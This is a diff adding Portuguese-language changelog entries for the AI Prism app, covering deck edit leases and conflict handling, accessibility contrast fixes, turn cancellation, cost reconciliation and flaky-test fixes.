+  inferior, esquerda) e uma grade (colunas e espaçamento) que é só uma guia do editor, desligada por padrão, e nunca é
+  salva nem exportada. Fundo e margens passam pela mesma operação de edição dos elementos, então desfazer/refazer,
+  Salvar/Descartar e a exportação .pptx os levam junto. A prévia do slide, que é uma parada do teclado, passa a mostrar o
+  anel de foco padrão do aplicativo.
+- **Salvar à mão com outra edição em andamento é recusado: `409 deck_busy` / `spreadsheet_busy` / `document_busy`**
+  com `{ phase, retryAfterMs }` e sem conteúdo (antes sobrescrevia em silêncio e roubava a concessão). A prévia do ajuste
+  por IA também segura a concessão agora, então uma segunda prévia ou um salvamento de outra aba esperam.
+- **O banco recusa (`55006`) toda escrita de conteúdo sob concessão alheia, sem exceção** (migração 0038): a saída
+  provisória da V1 (`app.lease_gate`, `markLegacyWrite`) foi removida. O titular continua passando por `app.artifact_claim`.
+- `busyBody` aceita a língua e devolve a mensagem de `<tipo>_busy` também em en e es (pt continua o padrão).
+- Os avisos de boa notícia dos estúdios («v5 salva») usam o aviso informativo do shell; `pushToast` dos estúdios continua sendo o de erro.
+- As gravações de versão enviam `If-Match` com a revisão do mesmo armazém do autosave e adotam a revisão da resposta, então o próximo autosave depois de restaurar ou salvar não conflita consigo mesmo.
+  Um `428` (cliente sem base) é registrado e nunca repetido; um `409` de conflito abre o diálogo de conflito existente.
+- **O botão de apresentar do editor de slides agora diz "Apresentar" e usa o ícone de apresentação de slides.** Antes
+  era só um triângulo de play sem texto; agora mostra uma tela com play (como o "Apresentação de Slides" do
+  PowerPoint) e o rótulo "Apresentar" / "Present" / "Presentar". A dica explica que abre em tela cheia e que Esc sai.
+- **Abas do diálogo de compartilhamento.** A aba selecionada ganha uma barra de destaque rente ao divisor (sem a
+  curva que aparecia sob o texto), foco visível por teclado e navegação por setas, Home e End (padrão ARIA de
+  abas), só com tokens do tema.
+- **Rodapé da barra lateral: menu da conta e crédito do gateway.** A linha com nome e e-mail no fim da barra
+  lateral agora abre um menu da conta (nome e e-mail completos, sem reticências), com Configurações e dois
+  submenus, Aparência e Idioma da interface, cada um mostrando o valor atual (por exemplo "Sistema (Escuro)").
+  Na barra recolhida, o avatar abre o mesmo menu. O botão de Configurações saiu do cabeçalho e o botão de
+  tema saiu da barra lateral (o tema continua no menu e em Configurações). A barra termina com
+  "Powered by Databricks Unity Gateway" (um ícone com dica na barra recolhida). O menu reserva um espaço vazio
+  para o consumo de budgets; nenhuma API de budget é chamada.
+- Usuários que nunca escolheram um tema seguem o tema padrão definido pelo admin
+  (`prism-theme-manual` marca a escolha explícita).
+- Sem logo de wordmark, a sidebar mostra o ícone da marca em vez do logo do AI Prism.
+
+### Removed
+
+- **Budgets mensais** (abas, regras por usuário/grupo, bloqueio de turnos e o anel do
+  taxímetro): limites e alertas de gasto passam a ser os **budgets nativos do workspace**.
+  O taxímetro, o `usage_ledger` e o dashboard de custos continuam. Rota
+  `/api/admin/budgets*` removida e `/api/usage/summary` não devolve mais `budget`/`display`.
+- Paleta Tailwind sem uso `ink.*` e `lava.600`/`lava.700`. `lava` fica como alias
+  obsoleto de `accent` (3 usos em `VoiceOverlay.jsx`).
+- **`DELETE /api/admin/shares/:id`.** A rota transitória (revogar sem motivo) foi removida e responde 404; use
+  `POST /api/admin/shares/:id/revoke` com `reason`.
+- **`ensureSpGrants`**: os GRANTs por requisição, feitos com a identidade de quem chamava, deram
+  lugar ao `migrate.mjs grants`.
+
+### Fixed
+
+- **Contraste de texto em WCAG AA** nas telas de boas-vindas, chat, Configurações e Deck Studio:
+  o axe `color-contrast` cai de 130 nós para 0 nas 16 execuções (2 temas × 2 viewports).
+  Novos valores de `--faint` (escuro `#858e9a`, claro `#626b75`), botões preenchidos sobre
+  `--accent-strong`, abas ativas com `--accent-text` e links do markdown em azul mais escuro no tema claro.
+- Pinch zoom volta a funcionar no celular: o meta viewport não define mais `maximum-scale=1.0`.
+- Em cold start, requisições simultâneas rodavam o DDL do schema cada uma na sua conexão;
+  agora todas esperam a mesma execução (`server/middleware/ensureReady.js`), e uma falha
+  ainda é tentada de novo na requisição seguinte.
+- O rótulo da ferramenta Web Fetch referenciava uma função fora de escopo (`truncate`) e
+  encerraria o turno com erro assim que a ferramenta fosse reativada (`server/turn.js`).
+- **Lista de anexos da barra lateral com anexos em objeto.** A consulta de `listSessions` lia cada anexo como texto e
+  mostraria o JSON inteiro do manifesto; agora usa o nome do pacote.
+- **Nomes de membros no texto e no manifesto.** O sanitizador de exibição do pacote usa a mesma lista de caracteres
+  inseguros do guard (controles C1, hífen suave, largura zero, bidi e BOM).
+- **Miniaturas: um acerto de cache não contorna mais a lista de versões de um compartilhamento.** As entradas de um
+  compartilhamento `versions` ficam em um escopo próprio, então uma versão que o dono acabou de abrir não é servida a
+  quem só recebeu outras versões. Compartilhamentos ao vivo (incluindo `all_versions`) agora devolvem a versão pedida
+  com `?v=`, não só a cabeça.
+- **Miniaturas: a revisão da cabeça vem da mesma linha do conteúdo.** Se a cabeça muda entre a checagem de acesso e a
+  leitura do conteúdo, o resultado não é guardado como imutável sob a revisão antiga.
+- **Miniaturas: as respostas 204 e 304 também declaram `Content-Type: image/svg+xml`.**
+- **Um gráfico cujo JSON perdeu as últimas chaves não some mais.** Quando a cerca `prism-block` fecha com o objeto ainda
+  aberto por faltarem só `}` ou `]` no final, o app completa os fechamentos e lê o bloco. Valor cortado no meio, texto
+  aberto ou qualquer outra coisa continua sendo descartado como antes. Na avaliação (CH9) isso acontecia em cerca de 2%
+  das respostas do modelo.
+- **Excluir um projeto agora apaga as imagens dos chats dele no volume.** `deleteProject` removia as
+  linhas (CASCADE) e deixava os arquivos órfãos. Na mesma transação ele coleta os `volume_path` de todos os
+  chats do projeto (de todos os membros) e, depois do commit, apaga os arquivos, no máximo 4 por vez; uma
+  falha não derruba a requisição e é contada em um único aviso.
+- **A cor do texto sobre cores do design system agora vem do contraste WCAG real.** `contrastOn` (decks,
+  cabeçalhos de seção das planilhas .xlsx e prévia dos modelos) deixou de usar um limiar de luminância e passa
+  a escolher entre branco e quase preto o que tem a maior razão de contraste, com empate para o escuro. Cores
+  de meio-tom que ficavam com texto branco a 3,6:1 ganham texto escuro acima de 4,5:1. Nenhuma cor do tema
+  muda, só a cor do texto por cima. A cópia local de `contrastOn` em `TemplateSlidePreview` foi removida.
+  Nota em `docs/ui-tokens.md`.
+- **Duas abas no mesmo deck não se sobrescrevem mais em silêncio** (migração `0014_deck_revision`). Cada deck
+  passa a ter uma revisão (`chat_decks.revision`, inteiro, 1 nos decks existentes), devolvida em `GET /api/decks/:id`.
+  `PATCH /api/decks/:id` e `POST /api/decks/:id/tweak` recebem a revisão em que a edição se baseou
+  (cabeçalho `If-Match` ou campo `baseRevision`); o `UPDATE` só casa com essa revisão e a incrementa na mesma
+  instrução. Uma base desatualizada responde `409 deck_conflict` com o deck atual (só do dono ou de membro, como o
+  `GET`) e não grava nada; a edição com IA conflita antes de chamar o modelo. Sem base (uma aba aberta antes do
+  deploy) a escrita é aceita, registrada num aviso `deck_revision_missing`, e também incrementa a revisão. Uma base
+  malformada é `400 deck_revision_invalid`; um deck que não é seu continua `404`, e o `403` de leitura vem antes de
+  qualquer conflito. O número `0013` foi pulado de propósito (reservado por uma tarefa cancelada).
+- **Duas edições com IA simultâneas do mesmo deck gastam o modelo uma vez só.** Antes de chamar o modelo, uma edição
+  que vai gravar toma um lease na linha do deck (`chat_decks.tweak_claim` e `tweak_claim_until`, também na
+  migração `0014`) com um único `UPDATE` condicional à revisão, sem segurar transação durante a chamada. Quem chega
+  com o lease já tomado recebe `409 deck_busy` antes de qualquer gasto, sem conteúdo do deck; quem tem uma base
+  desatualizada continua recebendo `409 deck_conflict`. A gravação final limpa o lease e confere a revisão em que
+  ele foi tomado; toda saída sem gravação (erro do modelo, recusa, gravação perdida para um salvamento) o devolve
+  antes de responder; e ele expira sozinho em 120 s se o processo morrer. A prévia (`preview:true`) não grava e
+  não precisa de lease. O estúdio mostra um aviso localizado e mantém a instrução.
+- **A gravação de uma edição com IA é protegida pelo token do próprio lease.** Se o lease de 120 s vence durante uma
+  chamada lenta ao modelo e outra edição assume o deck, a primeira deixa de gravar (o `UPDATE` exige
+  `tweak_claim` igual ao seu) e responde `409 deck_busy` (ou `409 deck_conflict` se a revisão mudou), sem conteúdo
+  do deck; o claim da sucessora e a gravação dela ficam intactos. Salvamentos normais continuam limpando qualquer lease.
+- **O estúdio de slides mostra o conflito** (en, pt-BR, es): **Recarregar a versão salva** ou **Manter a minha e
+  sobrescrever** (reenvia com a base nova). Enquanto o conflito não é resolvido, o autosave não envia nada
+  (sem laço de 409); **Tentar de novo** traz a pergunta de volta. Planilhas e documentos ficam fora (último
+  salvamento vence, como antes). Guia do usuário atualizado em EN, pt-BR e es.
+- **Quem perde o acesso no meio de uma edição recebe 404, não 500.** Se o criador do deck sai do projeto (ou é
+  removido) enquanto a edição com IA roda, a gravação final é recusada pela RLS (`42501`); `PATCH` e `POST …/tweak`
+  respondem `404 not_found`, sem conteúdo do deck e sem detalhe do banco, e registram um único aviso
+  `deck_access_lost`, sem identidade. Quem perdeu o acesso não consegue devolver o lease; ele expira sozinho em
+  120 s (se o acesso voltar antes, a edição seguinte recebe `409 deck_busy` até a expiração).
+- **Conexões MCP por nome já têm ferramentas no primeiro turno.** Ler `/api/tool-policy` (o cliente faz isso
+  ao carregar) aquece em segundo plano a admissão e a listagem de ferramentas das conexões do usuário, que
+  ficavam frias depois de reiniciar ou de 10 min parado. O aquecimento nunca fica no caminho do turno.
+- **O cache de admissão MCP é por usuário + serviço**, não só por serviço: a classe obtida com o token de um
+  usuário não admite nem recusa o mesmo serviço para outro.
+- **A edição por IA da planilha recusa mais de 4 imagens** (400 com `code` e `limit`, mensagem localizada na
+  tela) em vez de descartar as extras em silêncio.
+- **O estúdio de deck confere o tamanho total da requisição (46 MiB)** antes de enviar: duas notas de 9 MiB
+  ao lado de quatro imagens agora mostram o limite no idioma da interface, e não um 413 genérico.
+- **A prévia dos gráficos da planilha desenha as células com fórmula** com o valor calculado (antes ficavam
+  de fora); uma fórmula que a prévia não sabe calcular continua sendo um vazio, nunca um 0 falso.
+- **Mais de 12 blocos em uma resposta não somem mais em silêncio**: os extras ficam de fora e uma nota no fim
+  da resposta (no idioma escolhido) diz quantos.
+- **As instruções de uma planilha criada no chat são gravadas** junto com o resto do arquivo (se perdiam em
+  `commitTurnAnswer`).
+- **A capacidade de deck acompanha a conversa**: o bloco `deck-html` já gravado mantém a capacidade ligada em
+  um pedido de ajuste sem o substantivo "apresentação", e o classificador de intenção pula esses pedidos curtos.
+- **Os chips de ferramenta seguem o idioma da resposta** (pt, en, es), inclusive as ferramentas
+  `create_*`/`update_*`.
+- **Os argumentos das ferramentas de artefato têm teto** (2.000.000 de caracteres serializados): acima disso a
+  chamada falha antes de qualquer geração e o modelo recebe o limite para tentar de novo com menos conteúdo.
+- **`generate_image` só grava a linha da imagem junto com a resposta.** A ferramenta escreve o arquivo, mas a
+  linha em `chat_images` entra na transação do commit da resposta; um turno cancelado ou com erro não deixa
+  linha (e o arquivo é removido).
+- **Salvar um artefato cujo registro já foi varrido pela retenção responde 404**, não 200 (deck, planilha e
+  documento, incluindo a edição por IA que demorou).
+- **As skills nativas aparecem no idioma da interface** (aba Skills e selo do turno), com o texto do servidor
+  como reserva para uma skill que o cliente não conhece.
+- **A tela de projetos lê as conversas de cada projeto uma vez na abertura** (eram duas leituras por projeto).
+- **Os testes de extração de memória não falham mais sem pgvector**: usam a mesma sonda do restante do arquivo
+  e são pulados.
+- **O teste e2e do fluxo de 2.000 tokens conta trabalho** (lotes de escrita no DOM) em vez de medir tarefas de
+  50 ms, que oscilavam no CI.
+- **Tabela de usuários da aba Atividade em telas estreitas.** O e-mail não quebra mais em fragmentos; a tabela rola na horizontal.
+- **Um bloco quebrado não derruba a resposta**: cada bloco da mensagem fica num `BlockErrorBoundary`
+  (W1-6); um gráfico com dados inválidos vira o cartão "não foi possível exibir esta parte" e o texto e
+  os outros blocos continuam.
+- Uma mensagem salva com anexos como objetos (`[{ name, size }]`) não derruba mais o app inteiro
+  (erro React #31): os nomes são extraídos como texto.
+- Rolagem horizontal de blocos de código agora é alcançável pelo teclado (`scrollable-region-focusable`).
+- O botão de quebrar linhas do bloco de código tem área de toque de 44 × 44 px (antes 26 px de largura).
+- **Cabeçalho cobria a gaveta no celular**: o botão de fechar e a marca da barra lateral ficavam
+  atrás do cabeçalho do app; a gaveta e o fundo escurecido agora ficam por cima.
+- **Linhas de preço `tool:web_search*` não aparecem mais como modelos.** Elas usam a tabela de
+  overrides de modelos, mas ficam fora do catálogo do admin e dos seletores de modelo de chat e de
+  imagem (`server/serving.js`).
+- **Teste do prazo da busca não depende mais do relógio real.** O prazo total da cadeia
+  (`WEB_SEARCH_DEADLINE_MS`) passa a usar o relógio injetável do módulo; o teste conta tentativas em
+  vez de cronometrar 60 ms (falhava de forma intermitente na CI).
+- **A resposta de um turno é gravada numa única transação** (`server/db/turnCommit.js`,
+  `commitTurnAnswer`): os candidatos de gráfico da sessão, as linhas de artefato (deck, planilha,
+  documento, na ordem dos blocos), a mensagem do assistente e o rastro das tools entram juntos, e a
+  última checagem antes do `COMMIT` é o cancelamento. Parar (ou uma conexão que cai) enquanto a
+  resposta está sendo gravada, inclusive esperando um lock, agora desfaz tudo: nenhuma resposta,
+  artefato, rastro nem linha de uso do turno cancelado; o prompt do usuário fica (é a entrada do turno,
+  e `/continue` responde a ele). Antes, um cancelamento nesse momento deixava a gravação terminar.
+- **Sem artefato órfão quando a gravação falha**: um erro de banco em qualquer passo da resposta
+  desfaz o deck/planilha/documento já inseridos; o turno falha como antes e o uso gasto continua
+  registrado.
+- **`chat.turn.saved` fiel**: `true` exatamente quando a gravação da resposta foi confirmada (um
+  cancelamento depois do `COMMIT` mantém o turno salvo, `status=cancelled, saved=true`); um rollback
+  por cancelamento registra `saved=false` e uma linha `logger.info` com o `request_id`, sem conteúdo.
+- **Testes e2e de Custos quebrando a partir de 19/11/2026** (`client/e2e/costs.spec.mjs`): a página monta o
+  período padrão "Últimos 30 dias" a partir do relógio do navegador, mas o teste fixava as datas
+  `2026-10-20 → 2026-11-18`. Desde 19/11/2026 00:00 UTC três testes falhavam em toda branch, inclusive na
+  `main` (parâmetro `from`, nome do CSV e rótulo pt-BR um dia adiantados). Agora o teste congela o relógio do
+  navegador (`clock.setFixedTime`) em 18/11/2026 12:00 UTC, então passa em qualquer data, inclusive se virar a
+  meia-noite UTC no meio da execução. Só o teste muda; a página já estava correta.
+- **Falha de inicialização do Chrome no CI identificada no log** (`client/src/styles/tokens.browser.test.js`):
+  quando o Chrome não inicia no contêiner do GitHub Actions e o stderr traz a assinatura do dbus
+  (`dbus/bus.cc ... Could not parse server address`), os 8 testes de navegador agora são pulados
+  com o marcador `[infra-skip:chrome-launch]` e a linha do stderr que casou, em vez de falharem
+  como se fosse um bug do produto. Só esse caso vira skip, e só com `CI` definido: fora do CI, com
+  o Chrome encerrando, com outro stderr ou com qualquer asserção falhando dentro do navegador, o
+  teste continua reprovando. O classificador tem testes próprios no mesmo arquivo. O que os testes
+  verificam quando o Chrome inicia não mudou.
+- **`--fail-on-skip` aceita skips de infraestrutura marcados** (`tests/run.mjs`,
+  `tests/summary-reporter.mjs`): o reporter passa a registrar o motivo do skip, e no CI um skip cujo
+  motivo começa com `[infra-skip:` não reprova mais o passo de testes; cada um aparece no log como
+  `::warning::` com arquivo, teste e motivo. Qualquer outro skip continua reprovando o CI. Assim a
+  falha do dbus no Chrome deixa o passo verde e visível, sem precisar reexecutar o job.
+- **Parar (ou uma conexão que cai) agora cancela o turno de verdade**: o cancelamento chega à chamada
+  em andamento ao AI Gateway (abortada em menos de 1 s; `signal` em `streamChat`, `completeWithUsage`
+  e `generateImage` em `server/llm.js`), à tool em execução (`invokeTool` em `server/tools.js` para de
+  esperar na hora; a geração de imagem aborta e não grava imagem) e à fila de slides do deck
+  (`generateDeckFromOutline` em `server/deckHtmlGenerate.js` não começa novos slides e aborta os que
+  estão em andamento), além das chamadas de depois da resposta (título e embeddings, `generateTitle` e
+  `server/lib/embeddings.js`). Antes, só deixava de abrir novas rodadas: os slides continuavam chamando o modelo
+  e o deck era gravado depois que o usuário saiu.
+- **Um turno cancelado não grava nada, em nenhuma etapa**: nem resposta, nem deck/planilha/documento,
+  nem candidatos de gráfico, nem trace de tools, nem compactação automática, nem imagem gerada, nem a
+  conversa Genie a continuar, nem as linhas de custo (`usage_ledger`) de uma conversa existente — elas
+  ficam em buffer até o turno gravar a resposta (`server/usage.js`); um turno que falha sem cancelamento
+  continua registrando o que gastou — nem título ou embeddings de depois da resposta. A classificação de
+  intenção e a busca no histórico também são canceladas.
+  A mensagem do usuário continua sem resposta, e `/continue` a recupera. Se o cancelamento chega enquanto a resposta já está sendo gravada, a gravação
+  termina inteira (nunca fica meio turno salvo, como um deck sem a mensagem).
+- **Parar e enviar de novo não dá mais `409 turn_in_flight`**: o lock da sessão é liberado no momento
+  do cancelamento, sem esperar o trabalho abandonado terminar (antes, até 90 s de uma consulta Genie ou
+  toda a geração de slides), mesmo que a resposta ainda esteja sendo gravada: nesse caso o próximo turno da
+  sessão espera essa gravação terminar antes de escrever ou ler o histórico, para manter a ordem. Cada turno tem seu próprio sinal de cancelamento, que não vaza para o turno
+  seguinte da sessão. Limites conhecidos: as tools cujo backend ainda não recebe o sinal (polling do
+  Genie, statements SQL, chamadas MCP) deixam de ser esperadas na hora, mas a requisição remota segue até
+  o fim em segundo plano e o resultado é descartado; a transcrição de áudio/vídeo de um anexo não é
+  abortada (o turno só para quando ela termina, antes de abrir o stream).
+- **A data da última atividade da conversa agora anda com cada mensagem** (`server/ownerScopedWrites.js`):
+  antes, mandar uma mensagem numa conversa existente não atualizava `chat_sessions.updated_at` (o
+  `updateSession(..., {})` do fim do turno saía antes do UPDATE). Agora a gravação da mensagem atualiza a
+  data na mesma transação, e salvar um deck, planilha ou documento no estúdio também (atualizando a
+  conversa antes do artefato, na mesma ordem de locks da varredura, para que uma edição que comita
+  enquanto a varredura espera nunca seja apagada). A conversa usada sobe na lista lateral e a retenção
+  nunca apaga uma conversa ativa dentro do período (achados do QA na W2-5, rodadas 1 e 2).
+- Bordas `border-[var(--accent)]/40` (e similares) não geravam CSS no Tailwind 3.4 e caíam no
+  cinza padrão; nos arquivos de Configurações viraram `color-mix(...)` e aparecem como desenhado.
+- Um deck com nota do apresentador no slide 1 passava a abrir como "formato antigo" (a detecção
+  olhava só o tipo do primeiro slide; a API entrega `format: 'html'` no topo do deck).
+- **Chaves duplicadas nos catálogos de `studios`.** `deckStudio.htmlEdit.align` e `inspector.align`
+  estavam declaradas duas vezes, com o mesmo texto, em `en`, `pt` e `es`. A repetição foi removida;
+  o texto exibido não muda.
+- **Estilos dos componentes `.tsx` no build.** O Tailwind só varria `.js` e `.jsx`, então uma classe
+  usada apenas em um arquivo `.tsx` ou `.ts` ficaria de fora do CSS. A varredura agora inclui
+  `.ts` e `.tsx`, e a auditoria de tokens do `client/e2e` passa a contar também os `.tsx`.
+- **O limite de 25 agentes do Studio por dono vale também com criações simultâneas.** Criar e duplicar um agente
+  contam e inserem sob um lock transacional por dono, então duas requisições no limite não passam de 25 (antes
+  chegavam a 26).
+- **Autorizar abre a janela e o cartão passa a "aguardando" (agentes, T11).** A janela era aberta com `noopener`, que faz `window.open`
+  devolver `null` mesmo quando abriu; o cartão tratava isso como popup bloqueado. Agora abre normalmente e corta o `opener` em seguida.
+
+- **Uma credencial mais nova que expirou durante a corrida nunca é enviada (agentes, T11).** Quando o comparar-e-apagar de uma renovação
+  recusada não apaga nada, a credencial mais nova salva por outra réplica passa pela mesma regra de validade (expiração com margem). Se
+  expirou, é renovada **uma única vez** com o próprio refresh token, sob as mesmas regras; se isso falha ou não é possível, o agente
+  responde `auth_required`. Sem laço, e nenhuma credencial salva nesse meio-tempo é apagada.
+- Excluir, na barra lateral, o chat que está aberto agora pergunta antes quando o Studio de agentes tem mudanças não
+  salvas, e só exclui se a pessoa escolher "Descartar e sair". Ao reaplicar após um conflito (409), um nó que as duas
+  pessoas moveram para lugares diferentes mantém a sua posição e entra na lista de campos em conflito.
+- **O shard 4/4 do CI não trava mais até o limite de 15 min.** `server/ucSkills/user.turn.test.ts` assumia que algum arquivo
+  anterior já tinha migrado o banco `ai_prism`; num shard em que ele corre antes, o `DELETE` do `before` falhava e o `after`
+  esperava para sempre o `close` de um servidor que nunca subiu. O teste agora migra o banco por conta própria e o `after`
+  não espera um servidor inexistente. Quando o limite do shard estoura, `tests/run.mjs` passa a nomear o arquivo que estava rodando.
+- **O `databricks bundle deploy` de uma instalação nova não falha mais nos alertas de telemetria.** As descrições dos
+  alertas A2 e A7 usavam `${resources.dashboards.ai_prism_telemetry.url}`, que a CLI v1.19.0 não resolve (motor
+  direto: `cannot resolve`; Terraform: `Unsupported attribute "url"`) e que o `bundle validate` não detecta. Agora
+  o link é montado com `${workspace.host}/sql/dashboardsv3/<id>` (rota do rascunho). Um teste estático passa a recusar referências
+  `${resources.*}` fora de uma lista de campos comprovados, e o CI (CLI fixada em 1.28.0) roda `bundle plan` com o
+  motor direct quando há credenciais. A documentação de implantação (en, pt-BR, es) informa a faixa de CLI
+  suportada (Terraform só até a 1.19), `DATABRICKS_BUNDLE_ENGINE` e a solução para a colisão do nome do warehouse numa reinstalação.
+- **Dois rótulos que apontam para a mesma região nunca são somados.** Em `matchGeo`, nos candidatos (`geo.rows`, com
+  `collisions`) e na coluna de chave da planilha, «SP» seguido de «São Paulo» fica com o primeiro; o segundo vira sem chave e é
+  contado. Um mesmo rótulo repetido segue a regra do pivô.
+- **A tabela de um mapa por coordenadas mostra `lat`, `lng`, `value` e `label`**, em vez de `region` e `value`.
+- **Mapa do slide se recupera de uma falha passageira da geometria.** O preview tenta de novo, com espera crescente (3 tentativas);
+  se a geometria não carregar, mostra a tabela com os dados, como a exportação, em vez de um slide em branco.
+- **O validador de gráficos renderiza exatamente o que o modelo escreveu** (`shared/chartSpecValidate.ts`, D44).
+  Antes, dois nomes distintos que compartilhavam os primeiros 60 caracteres eram fundidos, somados ou
+  redirecionados: duas colunas de um heatmap viravam uma célula somada, dois grupos de um scatter viravam um,
+  e uma referência de formato (`highlight`, `sort`, `annotations`, `totals`) podia apontar para o elemento
+  errado. Agora toda chave de identidade (série, categoria, grupo, rótulo de ponto, distribuição, nó, item,
+  bullet, região) é comparada pelo texto completo e só é truncada na saída. Em caso de colisão vence o primeiro
+  elemento; o seguinte é removido e reportado como `unknown_key` no caminho estrutural, nunca com o texto.
+  Repetições exatas num namespace único (série, distribuição, bullet, raiz do treemap, região do mapa, rótulo
+  dentro de uma série) também perdem a cópia posterior; células repetidas de heatmap continuam somadas (regra do
+  pivô da v1). Referências só resolvem pelo texto completo de um elemento que sobreviveu e saem como o texto de
+  saída dele; um rótulo de nó do Sankey deixa de ser alvo de referência.
+- **Chaves ausentes, nulas e vazias seguem a mesma regra em todo o validador.** Um `null` explícito onde há
+  chave (rótulo de categoria, grupo, pai de treemap, chave de região) remove o elemento com `unknown_key`,
+  em vez de virar a chave vazia; um rótulo vazio de ponto de dispersão é uma chave admitida; uma referência
+  com série exige que essa série tenha o rótulo; e uma chave de região longa reporta `text_too_long`.
+- **Duas edições do mesmo deck na mesma resposta não se perdem mais.** Um `update_deck` depois de um `update_chart` (ou o contrário)
+  agora parte do deck já preparado nessa resposta, em vez de reler os slides gravados e descartar a edição anterior.
+- **Duas edições da mesma planilha na mesma resposta não se perdem mais.** Um `update_spreadsheet` depois de um `update_chart` (ou o
+  contrário) parte da planilha já preparada nessa resposta.
+- **Rótulos com halo (sankey) saíam ilegíveis no SVG do gráfico.** O filtro de atributos descartava `paint-order`, e o contorno claro do rótulo era pintado
+  por cima do texto. O atributo agora é mantido.
+- **Dois testes E2E deixam de oscilar na CI**: o de estados da aba Artefatos (agora com a lista de projetos realmente vazia, em vez de depender de um único frame de lista vazia herdada) e o do switch de Python nas Ferramentas (o stub de `/api/tool-policy` agora guarda o estado, como o app relê a política depois de cada PUT). Sem mudança de produto, sem mudar asserções nem workers.
+- **Três testes instáveis da CI ficaram determinísticos (somente testes, sem mudança de produto).** O E2E do botão
+  Configurações no celular aceita a medida subpixel (43,99999 px) do alvo de 44 px; o E2E do pino da barra lateral
+  automática move o mouse até o botão em vez de `hover()` (a gaveta que ele abre cobria o próprio alvo); e o teste
+  AC9 do agendador usa um `$now` em hora e meia, para que o próximo disparo horário nunca caia dentro da concessão
+  de 2 min, em qualquer horário do relógio.
+- **Três testes instáveis da CI e o caminho do detector de travamento no macOS.** `keepLease` ganhou `stop.drained()` (e
+  `settle` agora resolve quando a renovação em andamento termina), o que torna determinístico o teste "no renewal after
+  settle"; o teste E2E do cartão de raciocínio espera o layout assentar antes de clicar e confirma o efeito de cada clique;
+  `hangCandidates` compara caminhos resolvidos (`/tmp` e `/private/tmp`), preservando a ambiguidade do diagnóstico.
+- **O workflow `lakebase-branch.yml` deixa de aparecer como falho em 0 s em todo push.** O `env` do job usava o
+  contexto `runner`, que só existe a partir dos steps; o GitHub rejeitava o arquivo inteiro. O diretório de
+  evidência agora é definido em um step. O que o workflow faz quando roda de fato não muda.
+- **Custos coerentes entre rodapé da resposta, barra lateral e `/cost`**: o rodapé de cada resposta reprecificava os
+  tokens brutos a preço de lista (sem o desconto de cache), então a soma das conversas passava do total da barra
+  lateral. Agora o rodapé mostra o valor que o ledger gravou (`chat_messages.cost_usd`, migração 0032); o diálogo
+  `/cost` separa **Respostas** e **Overhead** (títulos, roteador, embeddings, busca na web…) e lista todo tipo de
+  chamada. A aba Custos passa a se chamar "Faturado (system tables, com atraso)", com tooltip sobre o atraso.
+  Nova página `docs/cost-reconciliation.md` (en, pt-BR, es).
+- **`/cost` mostra "Este mês" e "Total do chat"**: o gasto da conversa dentro da mesma janela e fuso da barra lateral, e o
+  gasto de toda a vida da conversa, rotulados. A soma das conversas "Este mês" mais o gasto sem conversa fecha com a barra
+  lateral, ao centavo, inclusive na virada do mês. O rodapé de cada resposta continua sendo o custo daquela resposta.
+- **Custos de IA superestimados na página de Custos e no dashboard `ai-costs`**: o custo diário de um endpoint
+  de Model Serving (que cobre todos os chamadores do workspace) era atribuído 100% ao app sempre que ele fazia
+  ao menos uma chamada no dia, porque o denominador do rateio somava só os tokens do próprio app. Agora o
+  denominador é o total de tokens do endpoint naquele dia, de qualquer chamador; o valor de IA é uma
+  **estimativa** da fatia do app (por proporção de tokens). Textos (en, pt-BR, es) e docs atualizados.
+- **Two flaky E2E specs**: `qa-mobile-tools-44` measured a Tools button the chat route had already replaced (it renders the composer in the welcome layout, then in the thread layout), and `mcp-apps` "a fourth View" clicked the next placeholder while the opened View was still growing from 240 to its reported height. Both now wait for the real condition (a settled box, a View at its reported height).
+- **Gate de changelog volta a ficar verde**: o fragmento `jcsn-bundle-cli120.md` usava a seção `Alterado`, que o `scripts/changelog-fragments.mjs` rejeita; passou a `Changed`, e o texto não mudou.
+- **Teste e2e do gráfico intermitente** (`client/e2e/message.spec.mjs`, "the chart has a text alternative
+  and a View data table"): o Recharts remonta as barras a cada quadro da animação de entrada, e a leitura
+  das cores em dois passos (localizar, depois ler) às vezes pegava nós já desanexados (cor `""`), falhando
+  em `fills.length >= 2`. Agora a leitura acontece numa única tarefa do navegador e o teste espera, com
+  `expect.poll`, as 2 séries × 4 barras pintadas em 2 cores antes de checar que o vermelho da marca não
+  aparece. Só o teste muda; o componente já estava correto (0 remontagens depois que o gráfico assenta).
+- **Teste de linearidade do sanitizador de CSS sem flake**: os testes de "~2 MB de CSS malformado"
+  comparavam o tempo de 1 MB e de 2 MB e falhavam sob carga de CPU (8 de 30 rodadas com todos os
+  núcleos ocupados), sem regressão real. Agora a linearidade é medida por **trabalho**, não por tempo:
+  `cssScanWork` (`server/sanitizeDsHtml.js`) conta cada caractere que a passada de CSS lê, inclusive
+  a leitura antecipada, e o teste exige no máximo 8 leituras por caractere e no máximo 5× as leituras
+  para 4× a entrada (linear dá 4×, quadrático 16×). Um teste fixa as chamadas de busca nativas da
+  passada (`indexOf`, regex…), para que uma nova busca não fique fora da contagem, e um teto de 5 s
+  por 2 MB fica como rede de segurança. 30 de 30 rodadas passam sob a mesma carga.
+- **Teste de navegador instável no CI** (`client/src/styles/tokens.browser.test.js`): falhava em
+  cerca de 3 de 4 execuções com `ENOTEMPTY: directory not empty, rmdir '<perfil>/Default'`, porque
+  o perfil temporário do Chrome era apagado enquanto os processos auxiliares do Chrome (que
+  sobrevivem ao processo principal) ainda gravavam nele. A limpeza agora espera o `close` do
+  processo (todos os auxiliares encerrados), com limite de tempo e SIGKILL de reserva, remove os
+  diretórios temporários com novas tentativas e só avisa, sem reprovar o teste, se a remoção falhar
+  (`tests/helpers/browserProcess.mjs`, testado por `tests/browserProcess.test.mjs`). O que o teste
+  verifica não mudou.
+- **A construção ao vivo do slide e o peek da barra lateral deixam de falhar de forma intermitente.** O quadro ao vivo
+  do deck só pintava depois de um "pronto" do iframe, e esse aviso podia se perder quando o template chegava no meio
+  da construção e trocava o documento: o slide ficava em branco até o fim. Agora o "pronto" carrega o identificador do
+  documento que o enviou e o ouvinte é registrado antes de o iframe carregar. Na barra lateral, o painel recolhido
+  continuava capturando o ponteiro enquanto deslizava para fora; um ponteiro que chegasse logo depois de desafixar a
+  barra nunca abria (ou perdia) o peek. O painel recolhido agora ignora o ponteiro.
+- **Compartilhar um agente com um grupo de nome longo mostra o erro certo.** O limite de 256 caracteres de um grupo agora
+  é medido depois de converter para minúsculas (como o servidor guarda), e o servidor e o diálogo usam a mesma constante.
+  Antes, 129 caracteres `İ` passavam no diálogo e o servidor recusava ao salvar.
